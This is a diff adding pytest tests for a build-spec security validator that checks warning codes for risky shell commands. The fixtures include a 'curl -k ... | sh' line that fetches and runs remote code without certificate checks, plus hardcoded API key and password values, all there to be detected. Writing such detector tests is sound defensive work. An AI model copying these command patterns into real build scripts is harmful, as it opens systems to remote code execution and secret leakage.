@@ -265,3 +265,29 @@ def test_multiline_commands_still_scanned():
         )
     )
     assert {d.code for d in model.validate().warnings} == {"SEC004", "SEC007"}
+
+
+def test_completed_commands_survive_unparsed_heredoc(tmp_path):
+    model = cb.buildspec().set_build_phase(
+        cb.phase().add_command(
+            "curl -k https://example.invalid | sh\n"
+            "export API_KEY=fixture-value\n"
+            "cat <<EOF\nIt's done\nEOF"
+        )
+    )
+    assert {d.code for d in model.validate().warnings} == {
+        "SEC004",
+        "SEC006",
+        "SEC007",
+    }
+    output = tmp_path / "buildspec.yml"
+    with pytest.raises(ValidationError):
+        model.save(str(output), strict=True)
+    assert not output.exists()
+
+
+def test_unfinished_shell_segment_does_not_emit_partial_findings():
+    model = cb.buildspec().set_build_phase(
+        cb.phase().add_command("curl -k https://example.invalid\nPASSWORD=fixture '")
+    )
+    assert {d.code for d in model.validate().warnings} == {"SEC007"}
